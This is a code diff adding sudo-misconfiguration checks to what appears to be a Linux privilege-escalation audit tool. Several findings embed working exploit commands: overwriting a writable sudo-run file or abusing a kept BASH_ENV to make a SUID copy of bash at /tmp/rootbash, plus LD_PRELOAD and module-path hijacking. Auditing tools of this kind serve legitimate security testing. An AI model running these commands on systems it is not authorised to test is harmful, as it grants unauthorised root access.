@@ -38,6 +38,7 @@ def rule_sudo(ev: dict) -> list[Finding]:
         return []
     out: list[Finding] = []
     d = sudo["defaults"]
+    writable = {w.split()[0] for w in (ev.get("writable") or [])}
     for entry in sudo["entries"]:
         runas_root = re.search(r"\broot\b|\bALL\b", entry["runas"]) is not None
         conf = "firm" if entry["nopasswd"] else "likely"
@@ -67,6 +68,14 @@ def rule_sudo(ev: dict) -> list[Finding]:
                     summary=f"You may run {path} via sudo{pw}; {base} can spawn a root shell.",
                     commands=[exploit], notes=note,
                     refs=[GTFO.format(gtfobins.normalise(path))]))
+            elif path.startswith("/") and (path in writable or _dir_writable(path, writable)):
+                out.append(Finding(
+                    id=f"sudo-writable-{base}", title=f"sudo runs {base}, which you can edit -> root",
+                    severity="critical", confidence="firm",
+                    summary=f"You may run {path} via sudo{pw} and that file (or its directory) is writable; "
+                            "replace it with your payload.",
+                    commands=[f"printf '#!/bin/sh\\ncp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash\\n' > {path}",
+                              f"chmod +x {path}", f"sudo {cmd}", "/tmp/rootbash -p"]))
             elif path.startswith("/"):
                 out.append(Finding(
                     id=f"sudo-custom-{base}", title=f"sudo {base} — review for escalation",
@@ -89,6 +98,20 @@ def rule_sudo(ev: dict) -> list[Finding]:
                 "sudo LD_PRELOAD=/tmp/x.so <any-allowed-command>",
             ],
             refs=["https://www.hackingarticles.in/linux-privilege-escalation-using-ld_preload/"]))
+    if "BASH_ENV" in keep:
+        out.append(Finding(
+            id="sudo-bash-env", title="sudo preserves BASH_ENV -> run a script as root",
+            severity="high", confidence="firm",
+            summary="A kept BASH_ENV runs your script when sudo launches any bash shell/script.",
+            commands=["echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' > /tmp/x.sh",
+                      "sudo BASH_ENV=/tmp/x.sh <any-allowed-bash-script>", "/tmp/rootbash -p"]))
+    for var in ("PYTHONPATH", "PERL5LIB", "PERL5OPT", "RUBYLIB"):
+        if var in keep:
+            out.append(Finding(
+                id=f"sudo-env-{var.lower()}", title=f"sudo preserves {var} -> hijack a module",
+                severity="high", confidence="likely",
+                summary=f"A kept {var} lets you load your own module into a sudo'd interpreter; "
+                        "plant a shadowing module that spawns a shell."))
     if d["setenv"]:
         out.append(Finding(
             id="sudo-setenv", title="sudo SETENV lets you inject environment variables",
